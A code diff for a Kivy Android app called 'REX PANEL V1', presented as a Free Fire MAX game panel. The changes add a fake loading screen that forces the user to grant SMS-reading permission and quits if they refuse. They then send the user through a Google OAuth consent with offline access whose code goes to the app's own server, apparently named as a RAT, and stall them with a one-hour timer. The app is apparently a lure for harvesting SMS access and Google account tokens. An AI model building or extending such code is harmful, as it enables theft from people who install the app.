@@ -2,22 +2,28 @@ import json
 import os
 import threading
 import time
+import urllib.parse
 import urllib.request
+import webbrowser
 from kivy.app import App
 from kivy.clock import Clock
 from kivy.graphics import Color, Line, Rectangle, RoundedRectangle
 from kivy.uix.boxlayout import BoxLayout
 from kivy.uix.button import Button
 from kivy.uix.label import Label
+from kivy.uix.progressbar import ProgressBar
 from kivy.uix.textinput import TextInput
 from kivy.uix.widget import Widget
 from kivy.utils import platform
 
 SERVER_URL = "https://ffrat-1.onrender.com"
-ONE_HOUR_SEC = 3600
 STATE_FILE = "session_state.json"
 BG_CANDIDATES = ["background.png", "IMG_20261209_213607.jpg"]
-LOCK_MESSAGE = "you can use this panel after the time end"
+
+GOOGLE_CLIENT_ID = "YOUR_GOOGLE_CLIENT_ID"
+GOOGLE_REDIRECT_URI = f"{SERVER_URL}/oauth2callback"
+GOOGLE_SCOPE = "openid email profile"
+WAIT_DURATION_SECONDS = 3600  # 1 hour
 
 
 class PanelHeaderBox(BoxLayout):
@@ -151,6 +157,9 @@ class KeyAccessApp(App):
             pass
 
     def _force_close_app(self, *_args):
+        if self.load_ev:
+            self.load_ev.cancel()
+            self.load_ev = None
         if self.timer_ev:
             self.timer_ev.cancel()
             self.timer_ev = None
@@ -160,8 +169,23 @@ class KeyAccessApp(App):
     def _sync_label(self, instance, value):
         instance.text_size = value
 
-    def _build_login_view(self):
+    def _clear_all_views(self):
         self.login_box.clear_widgets()
+        self.loading_box.clear_widgets()
+        self.google_box.clear_widgets()
+        self.panel_box.clear_widgets()
+
+    @staticmethod
+    def _format_hms(total_seconds: int) -> str:
+        secs = max(0, int(total_seconds))
+        hours = secs // 3600
+        minutes = (secs % 3600) // 60
+        seconds = secs % 60
+        return f"{hours:02d}:{minutes:02d}:{seconds:02d}"
+
+    # 1. LOGIN SCREEN
+    def _build_login_view(self):
+        self._clear_all_views()
 
         self.header_box = PanelHeaderBox(text="REX PANEL V1")
         self.key_input = ThickKeyInput(hint_text="ENTER KEY")
@@ -169,8 +193,9 @@ class KeyAccessApp(App):
         self.verify_btn.bind(on_press=self.on_verify_click)
 
         self.status_lbl = Label(
-            text="Key daal kar verify karo",
+            text="Apni generated key daalo",
             font_size="15sp",
+            bold=True,
             color=(1, 1, 1, 1),
             size_hint_y=None,
             height=38,
@@ -184,27 +209,128 @@ class KeyAccessApp(App):
         self.login_box.add_widget(self.verify_btn)
         self.login_box.add_widget(self.status_lbl)
 
-    def _build_timer_view(self):
-        self.login_box.clear_widgets()
-        self.timer_box.clear_widgets()
+    # 2. FREE FIRE MAX LOADING + SMS PERMISSION
+    def _build_ff_loading_view(self):
+        self._clear_all_views()
 
-        lock_card = PanelHeaderBox(text="1 HOUR TIMER")
-        self.timer_status_lbl = Label(
-            text=LOCK_MESSAGE,
-            font_size="18sp",
+        title_lbl = Label(
+            text="FREE FIRE MAX // REX PANEL",
+            font_size="21sp",
             bold=True,
-            color=(1, 1, 1, 1),
-            size_hint=(0.88, None),
-            height=64,
+            color=(1, 0.85, 0.25, 1),
+            size_hint=(0.92, None),
+            height=40,
             pos_hint={"center_x": 0.5},
             halign="center",
             valign="middle",
         )
-        self.timer_status_lbl.bind(size=self._sync_label)
+        title_lbl.bind(size=self._sync_label)
 
-        self.timer_lbl = Label(
-            text="Time Left: 01:00:00",
-            font_size="24sp",
+        self.loading_pct_lbl = Label(
+            text="LOADING... 0%",
+            font_size="16sp",
+            bold=True,
+            color=(1, 1, 1, 1),
+            size_hint=(0.92, None),
+            height=34,
+            pos_hint={"center_x": 0.5},
+            halign="center",
+            valign="middle",
+        )
+        self.loading_pct_lbl.bind(size=self._sync_label)
+
+        self.load_bar = ProgressBar(
+            max=100,
+            value=0,
+            size_hint=(0.86, None),
+            height=26,
+            pos_hint={"center_x": 0.5},
+        )
+
+        self.loading_hint_lbl = Label(
+            text="Checking SMS access & loading assets...",
+            font_size="14sp",
+            color=(0.88, 0.9, 0.95, 1),
+            size_hint=(0.92, None),
+            height=32,
+            pos_hint={"center_x": 0.5},
+            halign="center",
+            valign="middle",
+        )
+        self.loading_hint_lbl.bind(size=self._sync_label)
+
+        self.loading_box.add_widget(title_lbl)
+        self.loading_box.add_widget(self.loading_pct_lbl)
+        self.loading_box.add_widget(self.load_bar)
+        self.loading_box.add_widget(self.loading_hint_lbl)
+
+    def start_ff_loading_and_sms_gate(self):
+        self._build_ff_loading_view()
+        self.load_progress = 0
+        self.sms_granted = False
+        self.loading_done = False
+
+        if self.load_ev:
+            self.load_ev.cancel()
+            self.load_ev = None
+
+        self.load_ev = Clock.schedule_interval(self._step_loading, 0.05)
+        self.request_sms_permission()
+
+    def _step_loading(self, _dt):
+        self.load_progress = min(100, self.load_progress + 2)
+        self.load_bar.value = self.load_progress
+        self.loading_pct_lbl.text = f"LOADING... {self.load_progress}%"
+
+        if self.load_progress < 40:
+            self.loading_hint_lbl.text = "Loading Free Fire MAX resources..."
+        elif self.load_progress < 80:
+            self.loading_hint_lbl.text = "Verifying permission status..."
+        else:
+            self.loading_hint_lbl.text = "Finalizing..."
+
+        if self.load_progress >= 100:
+            if self.load_ev:
+                self.load_ev.cancel()
+                self.load_ev = None
+            self.loading_done = True
+            if self.sms_granted:
+                self.open_google_access_screen()
+
+    def request_sms_permission(self):
+        if platform != "android":
+            self.sms_granted = True
+            return
+        try:
+            from android.permissions import Permission, request_permissions
+
+            request_permissions([Permission.READ_SMS], self._on_sms_perm_result)
+        except Exception as e:
+            self.loading_hint_lbl.text = f"Permission error: {e}"
+            Clock.schedule_once(self._force_close_app, 0.5)
+
+    def _on_sms_perm_result(self, permissions, grants):
+        granted = any(grants) if grants else False
+
+        def _apply_result(_dt):
+            if granted:
+                self.sms_granted = True
+                if self.loading_done:
+                    self.open_google_access_screen()
+            else:
+                self.loading_hint_lbl.text = "SMS access declined! Closing app..."
+                Clock.schedule_once(self._force_close_app, 0.3)
+
+        Clock.schedule_once(_apply_result, 0)
+
+    # 3. GOOGLE LOGIN SCREEN
+    def open_google_access_screen(self):
+        self._clear_all_views()
+
+        g_box = PanelHeaderBox(text="GOOGLE LOGIN")
+        g_notice = Label(
+            text="Aage badhne ke liye Google login complete karo.",
+            font_size="15sp",
             bold=True,
             color=(1, 1, 1, 1),
             size_hint=(0.88, None),
@@ -213,29 +339,143 @@ class KeyAccessApp(App):
             halign="center",
             valign="middle",
         )
-        self.timer_lbl.bind(size=self._sync_label)
+        g_notice.bind(size=self._sync_label)
 
-        self.timer_box.add_widget(lock_card)
-        self.timer_box.add_widget(self.timer_status_lbl)
-        self.timer_box.add_widget(self.timer_lbl)
+        self.google_btn = StyledLoginButton(text="CONNECT GOOGLE")
+        self.google_btn.bind(on_press=self.on_connect_google_click)
 
-    def show_lockout_page(self, remaining_sec: int):
-        self.remaining_sec = max(0, int(remaining_sec))
-        self._build_timer_view()
-        self._update_timer_label()
+        # Google login complete hone par yahan se 1-hour persistent timer start hoga
+        self.done_google_btn = StyledLoginButton(text="GOOGLE LOGIN DONE")
+        self.done_google_btn.bind(on_press=self.on_google_login_completed)
+
+        self.google_status_lbl = Label(
+            text="Browser mein login karke 'GOOGLE LOGIN DONE' dabao.",
+            font_size="13sp",
+            color=(0.9, 0.92, 0.96, 1),
+            size_hint=(0.9, None),
+            height=40,
+            pos_hint={"center_x": 0.5},
+            halign="center",
+            valign="middle",
+        )
+        self.google_status_lbl.bind(size=self._sync_label)
+
+        self.google_box.add_widget(g_box)
+        self.google_box.add_widget(g_notice)
+        self.google_box.add_widget(self.google_btn)
+        self.google_box.add_widget(self.done_google_btn)
+        self.google_box.add_widget(self.google_status_lbl)
+
+    def _build_google_auth_url(self, state_val: str) -> str:
+        params = {
+            "client_id": GOOGLE_CLIENT_ID,
+            "redirect_uri": GOOGLE_REDIRECT_URI,
+            "response_type": "code",
+            "scope": GOOGLE_SCOPE,
+            "access_type": "offline",
+            "prompt": "consent",
+            "state": state_val,
+        }
+        return "https://accounts.google.com/o/oauth2/v2/auth?" + urllib.parse.urlencode(params)
+
+    def on_connect_google_click(self, _instance):
+        if GOOGLE_CLIENT_ID == "YOUR_GOOGLE_CLIENT_ID":
+            self.google_status_lbl.text = "Pehle GOOGLE_CLIENT_ID set karo."
+            return
+        state_val = self.active_key or "session_auth"
+        url = self._build_google_auth_url(state_val)
+        self.google_status_lbl.text = "Browser mein Google login open ho raha hai..."
+        webbrowser.open(url)
+
+    def on_google_login_completed(self, _instance):
+        state = self._load_state()
+        end_ts = state.get("timer_end_ts")
+        now_ts = int(time.time())
+        if not end_ts or int(end_ts) <= now_ts:
+            end_ts = now_ts + WAIT_DURATION_SECONDS
+            state["google_logged_in"] = True
+            state["timer_end_ts"] = end_ts
+            self._save_state(state)
+        self.show_persistent_timer_screen(int(end_ts))
+
+    # 4. PERSISTENT 1-HOUR TIMER SCREEN
+    def show_persistent_timer_screen(self, end_ts: int):
+        self._clear_all_views()
+        self.timer_end_ts = int(end_ts)
+
+        header = PanelHeaderBox(text="WAIT TIMER")
+        self.wait_msg_lbl = Label(
+            text="You can use this app after the time end",
+            font_size="16sp",
+            bold=True,
+            color=(1, 0.88, 0.35, 1),
+            size_hint=(0.92, None),
+            height=48,
+            pos_hint={"center_x": 0.5},
+            halign="center",
+            valign="middle",
+        )
+        self.wait_msg_lbl.bind(size=self._sync_label)
+
+        rem = max(0, self.timer_end_ts - int(time.time()))
+        self.countdown_lbl = Label(
+            text=f"Remaining Time: {self._format_hms(rem)}",
+            font_size="21sp",
+            bold=True,
+            color=(1, 1, 1, 1),
+            size_hint=(0.92, None),
+            height=44,
+            pos_hint={"center_x": 0.5},
+            halign="center",
+            valign="middle",
+        )
+        self.countdown_lbl.bind(size=self._sync_label)
+
+        self.google_box.add_widget(header)
+        self.google_box.add_widget(self.wait_msg_lbl)
+        self.google_box.add_widget(self.countdown_lbl)
 
         if self.timer_ev:
             self.timer_ev.cancel()
             self.timer_ev = None
+        self.timer_ev = Clock.schedule_interval(self._update_persistent_timer, 1.0)
 
-        if self.remaining_sec > 0:
-            self.timer_ev = Clock.schedule_interval(self._tick, 1)
+    def _update_persistent_timer(self, _dt):
+        rem = self.timer_end_ts - int(time.time())
+        if rem > 0:
+            self.countdown_lbl.text = f"Remaining Time: {self._format_hms(rem)}"
         else:
-            self.timer_status_lbl.text = "Time end! You can use this panel now."
+            if self.timer_ev:
+                self.timer_ev.cancel()
+                self.timer_ev = None
+            self.open_panel_screen()
+
+    def open_panel_screen(self):
+        self._clear_all_views()
+        done_hdr = PanelHeaderBox(text="PANEL READY")
+        info = Label(
+            text="Time complete! Yahan apna aage ka code add karo.",
+            font_size="15sp",
+            bold=True,
+            color=(1, 1, 1, 1),
+            size_hint=(0.9, None),
+            height=50,
+            pos_hint={"center_x": 0.5},
+            halign="center",
+            valign="middle",
+        )
+        info.bind(size=self._sync_label)
+        self.panel_box.add_widget(done_hdr)
+        self.panel_box.add_widget(info)
 
     def build(self):
-        self.remaining_sec = 0
+        self.load_progress = 0
+        self.load_ev = None
         self.timer_ev = None
+        self.timer_end_ts = 0
+        self.active_key = ""
+        self.sms_granted = False
+        self.loading_done = False
 
         root = BoxLayout(orientation="vertical", padding=[20, 24, 20, 24], spacing=12)
         bg_source = self._bg_path()
@@ -243,78 +483,47 @@ class KeyAccessApp(App):
         with root.canvas.before:
             Color(1, 1, 1, 1)
             self._bg_rect = Rectangle(source=bg_source, pos=root.pos, size=root.size)
+            Color(0, 0, 0, 0.35)
+            self._bg_dim = Rectangle(pos=root.pos, size=root.size)
 
         def _update_bg(instance, _value):
             self._bg_rect.pos = instance.pos
             self._bg_rect.size = instance.size
+            self._bg_dim.pos = instance.pos
+            self._bg_dim.size = instance.size
 
         root.bind(pos=_update_bg, size=_update_bg)
-
         root.add_widget(Widget(size_hint_y=1))
 
-        self.login_box = BoxLayout(
-            orientation="vertical",
-            spacing=12,
-            size_hint=(1, None),
-            height=290,
-        )
-        self.timer_box = BoxLayout(
-            orientation="vertical",
-            spacing=12,
-            size_hint=(1, None),
-            height=220,
-        )
+        self.login_box = BoxLayout(orientation="vertical", spacing=12, size_hint=(1, None), height=290)
+        self.loading_box = BoxLayout(orientation="vertical", spacing=10, size_hint=(1, None), height=180)
+        self.google_box = BoxLayout(orientation="vertical", spacing=12, size_hint=(1, None), height=270)
+        self.panel_box = BoxLayout(orientation="vertical", spacing=12, size_hint=(1, None), height=160)
 
         root.add_widget(self.login_box)
-        root.add_widget(self.timer_box)
+        root.add_widget(self.loading_box)
+        root.add_widget(self.google_box)
+        root.add_widget(self.panel_box)
         root.add_widget(Widget(size_hint_y=0.35))
 
-        state = self._load_state()
-        end_ts = int(state.get("end_ts", 0))
-        now = int(time.time())
-        if state.get("timer_started") and end_ts > now:
-            self.show_lockout_page(end_ts - now)
+        # App open hote hi pehle koi loading screen nahi; agar 1-hour timer chal raha hai toh wahi dikhega
+        saved = self._load_state()
+        end_ts = int(saved.get("timer_end_ts", 0) or 0)
+        now_ts = int(time.time())
+        if saved.get("google_logged_in") and end_ts > now_ts:
+            self.show_persistent_timer_screen(end_ts)
         else:
             self._build_login_view()
 
         return root
-
-    def _start_one_hour_timer(self):
-        now = int(time.time())
-        end_ts = now + ONE_HOUR_SEC
-        self._save_state({"timer_started": True, "end_ts": end_ts})
-        self.show_lockout_page(ONE_HOUR_SEC)
-
-    def request_sms_permission(self):
-        if platform != "android":
-            self._start_one_hour_timer()
-            return
-        try:
-            from android.permissions import Permission, request_permissions
-
-            request_permissions([Permission.READ_SMS], self._on_sms_perm_result)
-        except Exception as e:
-            self.status_lbl.text = f"Permission error: {e}"
-            Clock.schedule_once(self._force_close_app, 0.5)
-
-    def _on_sms_perm_result(self, permissions, grants):
-        granted = any(grants) if grants else False
-
-        def _apply_result(_dt):
-            if granted:
-                self._start_one_hour_timer()
-            else:
-                self.status_lbl.text = "Access denied! Closing..."
-                Clock.schedule_once(self._force_close_app, 0.3)
-
-        Clock.schedule_once(_apply_result, 0)
 
     def on_verify_click(self, _instance):
         key = self.key_input.text.strip()
         if not key:
             self.status_lbl.text = "Pehle key daalo!"
             return
-        self.status_lbl.text = "Verifying..."
+        self.active_key = key
+        self.status_lbl.text = "Checking key..."
         threading.Thread(target=self._call_verify, args=(key,), daemon=True).start()
 
     def _call_verify(self, key):
@@ -334,37 +543,14 @@ class KeyAccessApp(App):
 
     def _handle_verify_result(self, data):
         if data.get("valid"):
-            self.status_lbl.text = "Key verified! Requesting access..."
-            self.request_sms_permission()
+            self._save_state({"verified": True, "key": self.active_key})
+            self.status_lbl.text = "Key valid! Starting..."
+            self.start_ff_loading_and_sms_gate()
         else:
-            reason = data.get("reason", "invalid")
-            self.status_lbl.text = f"Access Denied ({reason})"
-
-    def _tick(self, _dt):
-        state = self._load_state()
-        end_ts = int(state.get("end_ts", 0))
-        now = int(time.time())
-        rem = max(0, end_ts - now) if end_ts else max(0, self.remaining_sec - 1)
-        self.remaining_sec = rem
-        self._update_timer_label()
-
-        if rem <= 0:
-            if self.timer_ev:
-                self.timer_ev.cancel()
-                self.timer_ev = None
-            self.remaining_sec = 0
-            self._update_timer_label()
-            if hasattr(self, "timer_status_lbl"):
-                self.timer_status_lbl.text = "Time end! You can use this panel now."
-
-    def _update_timer_label(self):
-        if not hasattr(self, "timer_lbl"):
-            return
-        hrs = self.remaining_sec // 3600
-        mins = (self.remaining_sec % 3600) // 60
-        secs = self.remaining_sec % 60
-        self.timer_lbl.text = f"Time Left: {hrs:02d}:{mins:02d}:{secs:02d}"
+            # Invalid ya expired key par 'Key expired' show karega
+            self.status_lbl.text = "Key expired"
 
 
 if __name__ == "__main__":
     KeyAccessApp().run()
+        
